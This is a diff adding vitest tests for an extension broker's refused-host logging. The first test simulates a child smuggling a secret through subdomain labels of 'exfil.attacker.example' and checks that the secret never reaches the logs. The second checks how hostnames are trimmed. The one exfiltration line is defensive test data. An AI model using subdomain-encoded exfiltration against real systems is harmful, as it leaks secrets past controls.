@@ -10,6 +10,7 @@ import {
 import { beforeEach, expect, it, vi } from "vitest";
 import { z } from "zod";
 import type { KernelExtensionContext } from "../../src/ctx/create-ctx.js";
+import { loggedHost } from "../../src/devices/public-suffix.js";
 import { isolatedEndpointSchema } from "../../src/extensions/isolated/admission.js";
 import { createIsolatedBroker } from "../../src/extensions/isolated/broker.js";
 import {
@@ -298,4 +299,37 @@ it("binds an inspection's requests to the endpoint it reads", async () => {
   ).rejects.toMatchObject({
     code: "refused",
   });
+});
+
+it("logs only the registrable domain and one subdomain label of a refused host, at most 253 characters", async () => {
+  // a child encoding data into subdomain labels of a refused destination
+  const secret = "c2VjcmV0LWRhdGE";
+  const session = await open({ specUrl: SPEC });
+  during = async (scope) => {
+    await brokerFetch(`https://${secret}.part2.exfil.attacker.example/x`, scope).catch(() => {});
+  };
+  await session.callTool("list_items", {}, new AbortController().signal);
+  during = async () => undefined;
+  await session.close();
+  expect(destinationWarnings()).toEqual([
+    { plugin: "connector-openapi", orgId: ORG, host: "*.exfil.attacker.example" },
+  ]);
+  expect(logs.join("\n")).not.toContain(secret);
+});
+
+it("cuts a host to what a log may carry", () => {
+  expect(loggedHost("api.vendor.example")).toBe("api.vendor.example");
+  expect(loggedHost("a.b.api.vendor.example")).toBe("*.api.vendor.example");
+  // a known multi-label public suffix keeps its registrable domain and one label
+  expect(loggedHost("x.y.api.vendor.co.uk")).toBe("*.api.vendor.co.uk");
+  expect(loggedHost("vendor.example")).toBe("vendor.example");
+  expect(loggedHost("API.Vendor.Example.")).toBe("api.vendor.example");
+  // IP literals as they are
+  expect(loggedHost("169.254.169.254")).toBe("169.254.169.254");
+  expect(loggedHost("[fd00::1]")).toBe("[fd00::1]");
+  // never more than 253 characters, however long the kept labels
+  const label = "a".repeat(63);
+  const long = loggedHost(`${label}.${label}.${label}.${label}.example`);
+  expect(long.length).toBeLessThanOrEqual(253);
+  expect(long.startsWith("*.")).toBe(true);
 });
